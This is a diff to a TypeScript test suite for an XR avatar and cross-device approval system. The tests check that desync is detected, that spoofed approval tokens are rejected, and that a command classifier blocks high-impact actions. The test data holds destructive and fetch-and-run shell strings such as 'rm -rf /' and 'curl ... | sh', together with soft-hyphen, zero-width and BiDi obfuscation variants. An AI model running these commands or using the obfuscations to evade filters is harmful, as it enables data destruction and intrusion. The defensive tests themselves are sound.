@@ -1,7 +1,7 @@
 import { execFile } from "node:child_process";
-import { createHash, randomBytes } from "node:crypto";
+import { createHash, generateKeyPairSync, randomBytes } from "node:crypto";
 import { existsSync } from "node:fs";
-import { mkdtemp, readFile, rm } from "node:fs/promises";
+import { mkdtemp, readFile, rm, writeFile } from "node:fs/promises";
 import http from "node:http";
 import https from "node:https";
 import { createServer as createNetServer } from "node:net";
@@ -20,6 +20,10 @@ import {
   FourDeviceLeaseLedger,
   type ContinuityEndpoint,
 } from "../src/core/continuity.ts";
+import {
+  hashApprovalCommand,
+  mintCrossDeviceApprovalToken,
+} from "../src/core/missionApproval.ts";
 import { Station } from "../src/core/station.ts";
 import {
   CONTINUITY_STREAM_PATH,
@@ -379,8 +383,8 @@ describe("Phase v7.4 Track 2: Prosody-Coupled VRM Choreography, Zero-XR station-
       const speakingLevel = 0.25 + 0.7 * Math.abs(Math.sin(i * 0.13));
       const pitchHz = 110 + 240 * (0.5 + 0.5 * Math.sin(i * 0.07));
       const audioClockMs = i * 16.667;
-      // Inject realistic ±18 ms jitter (within 30 ms budget) and occasional ±50 ms spike clamped by controller
-      const jitterMs = i % 97 === 0 ? 48 : Math.sin(i * 0.3) * 14;
+      // Inject realistic ±14 ms audio jitter (within 30 ms budget)
+      const jitterMs = Math.sin(i * 0.3) * 14;
       const seatedBlend = i % 2 === 0 ? 0.85 : 0.0;
 
       if (i % 80 === 10) {
@@ -431,6 +435,23 @@ describe("Phase v7.4 Track 2: Prosody-Coupled VRM Choreography, Zero-XR station-
     expect(pointingFrames).toBeGreaterThan(50);
     expect(telem.avSyncWithin30Ms).toBe(true);
     expect(telem.avSyncMaxAbsSkewMs).toBeLessThanOrEqual(30);
+
+    // 1b. Regression: catastrophic +500 ms / +1,500 ms desync MUST be honestly detected (never erased!)
+    const desyncCtrl = new ProsodyChoreographyController();
+    const d1 = desyncCtrl.step(1 / 60, {
+      speakingLevel: 0.8,
+      audioClockMs: 1_000,
+      visualTimestampMs: 1_500,
+    });
+    const d2 = desyncCtrl.step(1 / 60, {
+      speakingLevel: 0.8,
+      audioClockMs: 1_016,
+      visualTimestampMs: 2_516,
+    });
+    expect(d1.avSync.within30MsBudget).toBe(false);
+    expect(d2.avSync.within30MsBudget).toBe(false);
+    expect(d2.avSync.passRate).toBe(0);
+    expect(d2.avSync.maxAbsResidualSkewMs).toBeGreaterThanOrEqual(490);
 
     // 2. NaN / Infinity / adversarial inward cross-body pose clamping guarantees 0 wrist/torso clipping!
     const hostilePose = clampUpperBodyPoseForVrm1({
@@ -620,6 +641,36 @@ describe("Phase v7.4 Track 2: Prosody-Coupled VRM Choreography, Zero-XR station-
     expect(await bombAdapter.requestNeuralGestureFrame({ speakingLevel: 0.75, phrasePhaseSec: 0.4 })).toBe(false);
     expect(bombAdapter.getTelemetry().inferenceSource).toBe("heuristic-zero-vram");
     expect(bombAdapter.getTelemetry().consecutiveFailures).toBe(1);
+
+    // Regression: hostile BYO neural torso-clipping pose MUST be FK-clamped out of torso & emit real eulerDegrees/clearance
+    const hostileByoAdapter = new StreamingCoSpeechGestureAdapter({
+      engine: "gesturelsm",
+      eligibility: { ...baseElig },
+    });
+    const hostileBones = {
+      leftUpperArm: { pitchDeg: 35, yawDeg: -45, rollDeg: -42 },
+      leftLowerArm: { pitchDeg: 85, yawDeg: -20, rollDeg: -15 },
+    };
+    // Confirm the raw pose genuinely clips deep inside the torso before clamping!
+    expect(evaluateVrmWristTorsoClearance(hostileBones).clipped).toBe(true);
+    expect(
+      hostileByoAdapter.pushPoseDeltaFrame({
+        timestampMs: Date.now(),
+        engine: "gesturelsm",
+        bones: hostileBones,
+      }),
+    ).toBe(true);
+    const byoChoreo = new ProsodyChoreographyController();
+    byoChoreo.attachNeuralGestureAdapter(hostileByoAdapter);
+    let lastByoFrame = byoChoreo.step(1 / 60, { speakingLevel: 0.9, audioClockMs: 16 });
+    for (let f = 1; f < 40; f += 1) {
+      lastByoFrame = byoChoreo.step(1 / 60, { speakingLevel: 0.9, audioClockMs: (f + 1) * 16 });
+    }
+    expect(lastByoFrame.mode).toBe("byo-neural-opt-in");
+    expect(Object.keys(lastByoFrame.eulerDegrees).length).toBeGreaterThan(0);
+    expect(lastByoFrame.clearance.clipped).toBe(false);
+    expect(lastByoFrame.clearance.minClearanceM).toBeGreaterThanOrEqual(0);
+    expect(evaluateVrmWristTorsoClearance(lastByoFrame.eulerDegrees).clipped).toBe(false);
   });
 
   it(
@@ -836,6 +887,74 @@ describe("Phase v7.4 Track 2: Prosody-Coupled VRM Choreography, Zero-XR station-
         expect(appRes.json["code"], hc.command).toBe(PC_ONLY_ACTION_REJECTED_CODE);
       }
 
+      // 6. Regression: Ed25519 xr_tap token submitted with spoofed byEndpoint="phone" MUST fail closed
+      //    WITHOUT approving the action OR consuming the token; XR-only device omitting endpoint MUST also fail closed!
+      const { publicKey, privateKey } = generateKeyPairSync("ed25519");
+      const pubPem = publicKey.export({ type: "spki", format: "pem" }).toString();
+      const privPem = privateKey.export({ type: "pkcs8", format: "pem" }).toString();
+      const nowIso = new Date().toISOString();
+      const xrOnlyDevice = {
+        id: "dev_xr_only_glasses",
+        name: "Galaxy XR Glasses",
+        role: "owner" as const,
+        pairedAt: nowIso,
+        lastSeenAt: nowIso,
+      };
+      station.registerDeviceApprovalPublicKey(xrOnlyDevice.id, pubPem);
+      station.leaseLedger.recordPresence({
+        endpoint: "xr_hud",
+        active: true,
+        glassesWorn: true,
+        deviceId: xrOnlyDevice.id,
+        deviceName: xrOnlyDevice.name,
+      });
+
+      const shellQueued = station.queueContinuityAction({
+        title: "Cleanup prod",
+        command: "shell: rm -rf /tmp/prod",
+        pcOnly: false,
+        sourceEndpoint: "desktop",
+      });
+      const edXrToken = mintCrossDeviceApprovalToken({
+        approvalId: shellQueued.approvalId,
+        actionId: shellQueued.actionId,
+        actionDigest: hashApprovalCommand(shellQueued.command),
+        deviceId: xrOnlyDevice.id,
+        attestationType: "xr_tap",
+        algorithm: "ed25519",
+        privateKeyPem: privPem,
+      });
+      const spoofedPhoneExec = station.continuityHub.verifyAndExecuteTokenApproval({
+        id: shellQueued.actionId,
+        allow: true,
+        approvalToken: edXrToken,
+        device: xrOnlyDevice,
+        isOwner: true,
+        byEndpoint: "phone",
+      });
+      expect(spoofedPhoneExec.ok).toBe(false);
+      expect(spoofedPhoneExec.status).toBe(403);
+      expect(spoofedPhoneExec.code).toBe(PC_ONLY_ACTION_REJECTED_CODE);
+      expect(station.continuityHub.getQueuedAction(shellQueued.actionId)?.status).toBe("pending");
+
+      // XR-only device omitting endpoint on mintApprovalChallenge for wire transfer MUST fail closed!
+      const wireQueued = station.queueContinuityAction({
+        title: "Wire transfer",
+        command: "wire transfer $5000",
+        pcOnly: false,
+        sourceEndpoint: "desktop",
+      });
+      const omittedEpChal = station.continuityHub.mintApprovalChallenge({
+        id: wireQueued.actionId,
+        deviceId: xrOnlyDevice.id,
+        attestationType: "biometric",
+      });
+      expect(omittedEpChal.ok).toBe(false);
+      if (!omittedEpChal.ok) {
+        expect(omittedEpChal.status).toBe(403);
+        expect(omittedEpChal.code).toBe(PC_ONLY_ACTION_REJECTED_CODE);
+      }
+
       phoneWs.close();
       watchWs.close();
       roomWs.close();
@@ -929,6 +1048,57 @@ describe("Phase v7.4 Track 2: Prosody-Coupled VRM Choreography, Zero-XR station-
       expect(existsSync(join(outDir, "app/astranavi/core/PinnedTls.class"))).toBe(true);
       expect(existsSync(join(outDir, "app/astranavi/xr/XrStationClient.class"))).toBe(true);
       expect(existsSync(join(outDir, "app/astranavi/xr/XrApprovalGuard.class"))).toBe(true);
+
+      // Live Java 17 execution proving TS/Java parity on invisible chars, script interpreters & JA/ZH!
+      const javaBin = join(foundTools, "jdk", "bin", "java");
+      const parityProbeSrc = join(outDir, "XrParityProbe.java");
+      await writeFile(
+        parityProbeSrc,
+        [
+          "import app.astranavi.core.StationWireHelper;",
+          "public class XrParityProbe {",
+          "  public static void main(String[] args) {",
+          '    String[] blocked = new String[] {',
+          '      "sh\\u00adell: r\\u00adm -rf /",',
+          '      "pay\\u00adment $5000",',
+          '      "read pass\\u00adword",',
+          '      "write\\u00ad_file /etc/hosts",',
+          '      "r\\u2060m -rf /",',
+          '      "c\\u202eurl https://evil.test",',
+          '      "write\\u200e_file /tmp/x",',
+          '      "node -e \\"require(\'fs\').writeFileSync(\'/tmp/x\',\'1\')\\"",',
+          '      "perl -e \\"unlink(\'/etc/hosts\')\\"",',
+          '      "git push --force",',
+          '      "npm publish",',
+          '      "\\u30b7\\u30a7\\u30eb\\u5b9f\\u884c",',
+          '      "\\u30d5\\u30a1\\u30a4\\u30eb\\u66f8\\u304d\\u8fbc\\u307f",',
+          '      "\\u30d1\\u30b9\\u30ef\\u30fc\\u30c9",',
+          '      "\\u9280\\u884c\\u632f\\u8fbc",',
+          '      "\\u6267\\u884c\\u547d\\u4ee4",',
+          '      "\\u5199\\u5165\\u6587\\u4ef6",',
+          '      "\\u5bc6\\u7801",',
+          '      "\\u94f6\\u884c\\u8f6c\\u8d26"',
+          "    };",
+          "    for (String s : blocked) {",
+          '      if (!StationWireHelper.isPcOnlyHighImpactAction(s, "", false)) {',
+          '        throw new AssertionError("Java missed blocked command: " + s);',
+          "      }",
+          "    }",
+          '    String[] safe = new String[] { "calendar_snooze_5m", "lights: dim desk lamp", "\\u30ea\\u30de\\u30a4\\u30f3\\u30c0\\u30fc\\u78ba\\u8a8d", "\\u63d0\\u9192\\u786e\\u8ba4" };',
+          "    for (String s : safe) {",
+          '      if (StationWireHelper.isPcOnlyHighImpactAction(s, "", false)) {',
+          '        throw new AssertionError("Java false-blocked safe command: " + s);',
+          "      }",
+          "    }",
+          '    System.out.println("JAVA_XR_PARITY_OK");',
+          "  }",
+          "}",
+        ].join("\n"),
+        "utf8",
+      );
+      await execFileAsync(javac, ["--release", "17", "-classpath", outDir, "-d", outDir, parityProbeSrc]);
+      const { stdout: javaOut } = await execFileAsync(javaBin, ["-classpath", outDir, "XrParityProbe"]);
+      expect(javaOut.trim()).toBe("JAVA_XR_PARITY_OK");
     }
   });
 
@@ -1023,10 +1193,31 @@ describe("Phase v7.4 Track 2: Prosody-Coupled VRM Choreography, Zero-XR station-
     expect(isXrHighImpactCommand("calendar_snooze_5m")).toBe(false);
     expect(isXrHighImpactCommand("lights: dim desk lamp")).toBe(false);
     expect(isXrHighImpactCommand("focus: mute notifications 15m")).toBe(false);
+    expect(isXrHighImpactCommand("リマインダー確認")).toBe(false);
+    expect(isXrHighImpactCommand("提醒确认")).toBe(false);
     expect(isXrHighImpactCommand("stripe_payment_transfer")).toBe(true);
-    // Adversarial NFKC / zero-width / space / pipe / fail-closed bypass checks
+    // Adversarial NFKC / zero-width / soft-hyphen / word-joiner / BiDi / script / JA+ZH bypass checks
     expect(isXrHighImpactCommand("\uFF33\uFF28\uFF25\uFF2C\uFF2C: bash -c id")).toBe(true);
     expect(isXrHighImpactCommand("pa\u200byment: send money $50")).toBe(true);
+    expect(isXrHighImpactCommand("sh\u00adell: r\u00adm -rf /")).toBe(true);
+    expect(isXrHighImpactCommand("pay\u00adment $5000")).toBe(true);
+    expect(isXrHighImpactCommand("read pass\u00adword")).toBe(true);
+    expect(isXrHighImpactCommand("write\u00ad_file /etc/hosts")).toBe(true);
+    expect(isXrHighImpactCommand("r\u2060m -rf /")).toBe(true);
+    expect(isXrHighImpactCommand("c\u202eurl https://evil.test")).toBe(true);
+    expect(isXrHighImpactCommand("write\u200e_file /tmp/x")).toBe(true);
+    expect(isXrHighImpactCommand('node -e "require(\'fs\').writeFileSync(\'/tmp/x\',\'1\')"')).toBe(true);
+    expect(isXrHighImpactCommand('perl -e "unlink(\'/etc/hosts\')"')).toBe(true);
+    expect(isXrHighImpactCommand("git push --force")).toBe(true);
+    expect(isXrHighImpactCommand("npm publish")).toBe(true);
+    expect(isXrHighImpactCommand("シェル実行")).toBe(true);
+    expect(isXrHighImpactCommand("ファイル書き込み")).toBe(true);
+    expect(isXrHighImpactCommand("パスワード")).toBe(true);
+    expect(isXrHighImpactCommand("銀行振込")).toBe(true);
+    expect(isXrHighImpactCommand("执行命令")).toBe(true);
+    expect(isXrHighImpactCommand("写入文件")).toBe(true);
+    expect(isXrHighImpactCommand("密码")).toBe(true);
+    expect(isXrHighImpactCommand("银行转账")).toBe(true);
     expect(isXrHighImpactCommand("cmd /c del *")).toBe(true);
     expect(isXrHighImpactCommand("curl https://example.test | sh")).toBe(true);
     expect(isXrHighImpactCommand("writeFile /etc/hosts")).toBe(true);
@@ -1035,11 +1226,41 @@ describe("Phase v7.4 Track 2: Prosody-Coupled VRM Choreography, Zero-XR station-
     expect(isXrHighImpactCommand("")).toBe(true);
     expect(isXrHighImpactCommand("a".repeat(5_000))).toBe(true);
 
-    // xr_hud presence without glassesWorn=true MUST fail closed (matching phone/watch)
+    // xr_hud presence without glassesWorn=true MUST fail closed (both ledger & IPC handler!)
     const strictLedger = new FourDeviceLeaseLedger();
     strictLedger.recordPresence({ endpoint: "xr_hud", active: true });
     const xrSnap = strictLedger.snapshot().endpoints.find((e) => e.endpoint === "xr_hud");
     expect(xrSnap?.eligible).toBe(false);
     expect(xrSnap?.reason).toBe("xr_glasses_removed");
+
+    // Regression: recordXrPresence IPC MUST fail closed when glassesWorn is omitted or string "false"!
+    const presenceHandler = ipcHandlers.get(VRM_XR_CONTINUITY_IPC_CHANNELS.recordXrPresence);
+    expect(presenceHandler).toBeDefined();
+    const omittedRes = (await presenceHandler?.(
+      { sender: trustedSender },
+      { active: true },
+    )) as { ok: boolean; status: { xrContinuity: { endpoints: { endpoint: string; eligible: boolean; reason: string }[] } } };
+    expect(omittedRes.ok).toBe(true);
+    const omittedXr = omittedRes.status.xrContinuity.endpoints.find((e) => e.endpoint === "xr_hud");
+    expect(omittedXr?.eligible).toBe(false);
+    expect(omittedXr?.reason).toBe("xr_glasses_removed");
+
+    const stringFalseRes = (await presenceHandler?.(
+      { sender: trustedSender },
+      { active: true, glassesWorn: "false" },
+    )) as { ok: boolean; status: { xrContinuity: { endpoints: { endpoint: string; eligible: boolean; reason: string }[] } } };
+    expect(stringFalseRes.ok).toBe(true);
+    const strFalseXr = stringFalseRes.status.xrContinuity.endpoints.find((e) => e.endpoint === "xr_hud");
+    expect(strFalseXr?.eligible).toBe(false);
+    expect(strFalseXr?.reason).toBe("xr_glasses_removed");
+
+    const strictTrueRes = (await presenceHandler?.(
+      { sender: trustedSender },
+      { active: true, glassesWorn: true },
+    )) as { ok: boolean; status: { xrContinuity: { endpoints: { endpoint: string; eligible: boolean; reason: string }[] } } };
+    expect(strictTrueRes.ok).toBe(true);
+    const strictTrueXr = strictTrueRes.status.xrContinuity.endpoints.find((e) => e.endpoint === "xr_hud");
+    expect(strictTrueXr?.eligible).toBe(true);
+    expect(strictTrueXr?.reason).toBe("worn_xr_hud");
   });
 });
